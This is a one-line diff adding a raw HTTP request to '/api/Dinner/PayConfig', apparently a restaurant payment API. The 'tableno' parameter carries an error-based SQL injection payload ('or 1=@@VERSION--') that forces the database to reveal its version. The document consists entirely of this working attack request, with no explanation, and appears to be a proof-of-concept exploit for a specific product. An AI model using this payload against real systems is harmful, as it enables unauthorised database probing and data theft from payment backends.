@@ -1,0 +1,1 @@
+GET /api/Dinner/PayConfig?branchno&tableno=1'+or+1=@@VERSION--&uuid HTTP/1.1
